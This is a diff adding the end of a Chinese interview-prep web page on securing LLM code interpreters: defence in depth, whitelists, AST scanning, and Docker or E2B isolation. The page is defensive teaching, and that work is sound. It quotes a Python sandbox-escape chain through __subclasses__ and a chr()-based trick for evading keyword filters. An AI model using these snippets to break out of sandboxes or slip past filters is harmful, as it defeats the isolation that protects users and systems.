+      <div style="color:#34d399;font-weight:700;font-size:.9em;margin-bottom:8px;">第三层：说白名单/黑名单的系统性设计</div>
+      <div style="font-size:.87em;color:var(--text-muted);line-height:1.75;">不能只列几个显而易见的危险模块。白名单按业务场景定义，黑名单要覆盖所有攻击面包括危险代码模式（__subclasses__ 继承链遍历）。推荐用 <strong>ast.parse 做语法级分析</strong>，比字符串正则更可靠，不会被字符串拼接绕过。</div>
+    </div>
+  </div>
+
+  <div style="margin-top:16px;">
+    <div style="color:var(--accent4);font-weight:700;margin-bottom:12px;font-size:.95em;">🔥 面试官可能追问的问题</div>
+    <div class="accordion">
+      <div class="acc-header" onclick="toggleAcc(this)">
+        追问：「如何防止 Python 沙箱逃逸？」
+        <span class="acc-arrow">▶</span>
+      </div>
+      <div class="acc-body">
+        <p><strong>标准答法：</strong>受限 exec 无法完全防止有经验的攻击者通过继承链遍历（<code>[].__class__.__bases__[0].__subclasses__()</code>）等手段逃逸，这是 Python 语言本身的限制。</p>
+        <p style="margin-top:10px;"><strong>生产推荐：</strong>使用 Docker 或 E2B，用操作系统级别的隔离替代语言级别的限制，安全性更有保证。这个答法展示了对问题边界的清醒认识，比说"白名单能解决所有问题"更有说服力。</p>
+      </div>
+    </div>
+    <div class="accordion">
+      <div class="acc-header" onclick="toggleAcc(this)">
+        追问：「实际项目里有没有拦截到真实攻击？」
+        <span class="acc-arrow">▶</span>
+      </div>
+      <div class="acc-body">
+        <p><strong>参考答法（拓业智询数据）：</strong>上线三个月，静态扫描层共拦截数十次异常代码：大部分是 LLM 生成时意外包含了 <code>import os</code>（LLM 的幻觉，并非恶意）；少数是测试人员的渗透测试。没有发生任何生产安全事故。</p>
+        <p style="margin-top:10px;">这个数据说明：<strong>大多数危险代码来自 LLM 幻觉，而非用户恶意攻击</strong>，但安全机制不能因此放松，因为两类风险同样存在。</p>
+      </div>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">面试</span><span class="tag">大模型工程师</span><span class="tag">威胁模型</span><span class="tag">系统设计</span><span class="tag">沙箱逃逸</span><span class="tag">阿里面试</span></div>
+</div>
+
+<!-- ========== SUMMARY ========== -->
+<div class="section" id="summary">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(56,189,248,.15);color:#38bdf8;">📌</div>
+    <div class="sec-titles">
+      <h2>核心结论</h2>
+      <div class="sub">从面试问题出发，系统掌握 Code Interpreter 安全设计的工程原则</div>
+    </div>
+  </div>
+
+  <div class="kp-grid">
+    <div class="kp-card" style="border-color:rgba(239,68,68,.4);background:var(--danger-bg);">
+      <h4 style="color:#f87171;">❶ exec() 直接用是不可接受的</h4>
+      <p>攻击场景不是假设，而是真实存在的威胁：删文件、读敏感数据、外传用户数据。在银行等合规场景，一次数据泄露可能引发监管问责。</p>
+    </div>
+    <div class="kp-card" style="border-color:rgba(251,146,60,.4);background:rgba(251,146,60,.06);">
+      <h4 style="color:#fb923c;">❷ 安全设计要有纵深</h4>
+      <p>Prompt 层 + 静态扫描层 + 沙箱执行层 + 超时监控层，<strong>四层叠加才是完整方案</strong>。单层防御必然被绕过，多层防御让攻击者同时突破所有层的概率极低。</p>
+    </div>
+    <div class="kp-card" style="border-color:rgba(52,211,153,.4);background:var(--safe-bg);">
+      <h4 style="color:#34d399;">❸ 白名单比黑名单更安全</h4>
+      <p>黑名单是"已知危险都禁止"，白名单是"未明确允许的都禁止"。业务场景清晰时（如数据分析只需 pandas/numpy），优先用白名单，防御面更小更精确。</p>
+    </div>
+    <div class="kp-card" style="border-color:rgba(129,140,248,.4);background:rgba(129,140,248,.06);">
+      <h4 style="color:#818cf8;">❹ ast.parse 比字符串正则更可靠</h4>
+      <p>正则可以被 <code>chr(111)+chr(115)</code>（构造"os"）等手段绕过。AST 解析基于语法树，能检测精细代码结构，不容易被字符串技巧欺骗。</p>
+    </div>
+  </div>
+
+  <div style="background:var(--bg-card);border:1px solid var(--border);border-radius:14px;padding:22px;margin-top:16px;">
+    <div style="color:var(--accent);font-weight:700;margin-bottom:14px;">⚡ 方案选型速查</div>
+    <div class="table-wrap" style="margin:0;">
+      <table>
+        <thead><tr><th>场景</th><th>推荐方案</th><th>核心理由</th></tr></thead>
+        <tbody>
+          <tr><td>开发 / 原型验证</td><td>受限 exec 环境</td><td>零成本，快速迭代，安全要求低</td></tr>
+          <tr><td>内部系统（非公网）</td><td>受限 exec + 静态扫描</td><td>代价小，攻击面有限</td></tr>
+          <tr><td>快速上线 / 产品初期</td><td>E2B 云端沙箱</td><td>安全性高，零运维，按需付费</td></tr>
+          <tr><td>生产自建 / 大规模</td><td>Docker 容器池</td><td>OS 级隔离，成本可控，预热池降延迟</td></tr>
+          <tr><td>银行 / 金融合规场景</td><td>Docker + 代码签名 + 审计日志</td><td>合规审计要求，数据不出域</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <div class="tip tip-success" style="margin-top:16px;">
+    ✅ <strong>作者实战数据</strong>：「拓业智询」上线三个月，方案完成生产验证，拦截数十次异常代码，支撑客户经理数据分析需求，<strong>零安全事故</strong>。
+    <br><br>
+    来源：<a href="https://mp.weixin.qq.com/s/F2QU3cSO7sOW9ZPVAEkt_w" target="_blank">吴师兄学大模型 · 阿里面试官问："你的 RAG 系统上线之后，用户反馈答案不对……"</a>
+  </div>
+  <div class="tags"><span class="tag">Code Interpreter</span><span class="tag">沙箱安全</span><span class="tag">纵深防御</span><span class="tag">白名单</span><span class="tag">AST</span><span class="tag">生产实战</span><span class="tag">大模型工程师</span></div>
+</div>
+
+</main>
+</div>
+
+<script>
+// ===== THEME =====
+function setTheme(t) {
+  document.documentElement.setAttribute('data-theme', t);
+  localStorage.setItem('ci_theme', t);
+  document.querySelectorAll('.theme-btn').forEach(b => {
+    b.classList.remove('active');
+    if ((t==='dark'&&b.textContent.includes('深色'))||(t==='light'&&b.textContent.includes('浅色'))||(t==='auto'&&b.textContent.includes('混搭')))
+      b.classList.add('active');
+  });
+}
+(function(){ setTheme(localStorage.getItem('ci_theme')||'dark'); })();
+
+// ===== SCROLL =====
+function goto(id) {
+  const el = document.getElementById(id);
+  if (el) el.scrollIntoView({ behavior:'smooth', block:'start' });
+}
+
+// ===== ACCORDION =====
+function toggleAcc(header) {
+  const body = header.nextElementSibling;
+  const arrow = header.querySelector('.acc-arrow');
+  const open = body.classList.contains('open');
+  body.classList.toggle('open', !open);
+  arrow.classList.toggle('open', !open);
+}
+
+// ===== SIDEBAR ACTIVE =====
+(function(){
+  const sections = document.querySelectorAll('.section[id]');
+  const sidebarItems = document.querySelectorAll('.sidebar-item');
+  const navBtns = document.querySelectorAll('.nav-btn');
+  const idMap = {};
+  sidebarItems.forEach(item => {
+    const m = (item.getAttribute('onclick')||'').match(/goto\('(.+?)'\)/);
+    if (m) idMap[m[1]] = item;
+  });
+  function updateActive() {
+    let current = '';
+    sections.forEach(sec => {
+      if (sec.getBoundingClientRect().top <= 120) current = sec.id;
+    });
+    sidebarItems.forEach(i => i.classList.remove('active'));
+    navBtns.forEach(b => b.classList.remove('active'));
+    if (current && idMap[current]) {
+      idMap[current].classList.add('active');
+      navBtns.forEach(b => {
+        if ((b.getAttribute('onclick')||'').includes(current)) b.classList.add('active');
+      });
+    }
+  }
+  window.addEventListener('scroll', updateActive, { passive:true });
+  updateActive();
+})();
+</script>
+</body>
+</html>
